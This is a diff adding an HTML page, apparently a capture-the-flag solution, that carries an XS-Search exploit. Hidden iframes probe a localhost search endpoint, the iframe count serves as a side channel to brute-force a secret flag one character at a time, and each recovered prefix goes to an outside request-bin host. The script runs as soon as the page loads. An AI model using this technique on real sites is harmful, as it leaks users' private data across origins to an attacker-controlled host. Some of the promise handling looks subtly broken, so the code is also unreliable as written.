@@ -1,0 +1,59 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Document</title>
+</head>
+<body>
+    <h1>XS-Search Site</h1>
+
+        <script>
+        const requestbin = "https://sxnhcbk.request.dreamhack.games"
+
+        async function req(url) {
+            return new Promise((resolve, reject) => {
+                const fr = document.createElement("iframe");
+                fr.src = url;
+                fr.style.display = "none";
+
+                fr.onload = resolve(fr);
+                fr.onerror = reject(null);
+
+                document.body.appendChild(fr);
+            })
+        }
+
+        async function search(query) {
+            const ifr = await req(`http://localhost:8000/search?query=${query}`);
+
+            if (!ifr) return false;
+
+            const count = ifr.contentWindow.length;
+
+            document.body.removeChild(ifr);
+
+            return count > 0;
+        }
+
+        async function exploit() {
+            let chars = "_abcdefghijklmnopqrstuvwxyz0123456789"
+            let secret_length = 36;
+            let secret = "DH{";
+
+            for (let i = 0; i < secret_length; i++) {
+                for (let c of chars) {
+                    if (await search(secret + c)) {
+                        secret += c;
+                        fetch(`${requestbin}/?flag=${secret}`);
+                        console.log("Found: ", secret);
+                        break;
+                    }
+                }
+            }
+        }
+
+        exploit()
+    </script>
+</body>
+</html>
